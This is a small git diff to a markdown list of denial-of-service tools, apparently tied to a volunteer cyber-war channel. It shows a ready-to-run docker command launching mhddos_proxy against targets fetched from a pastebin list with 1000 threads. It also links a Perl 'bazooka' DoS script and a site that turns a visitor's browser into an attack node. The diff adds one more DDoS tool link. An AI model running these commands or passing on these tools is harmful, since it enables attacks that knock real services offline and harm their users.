@@ -33,6 +33,7 @@ Mirror: [📓 Digital Combatant Cyber War](https://t.me/ITArMOfUKEnG100/275)
 ```docker run -it --rm --pull always ghcr.io/porthole-ascend-cinnamon/mhddos_proxy:latest -c https://pastebin.com/raw/vLN81LDa -t 1000 --debug```
 
 - https://github.com/rickgds80/rick_dos - PERL bazooka with loadbalancing check, tor + proxychains examples in readme
+- https://github.com/ddosSepar/ddosSepar.github.io 
 
 ### Bairaktars
 - https://obijmy.com - most simple, open tab and see your PC do the rest (VPN advised)
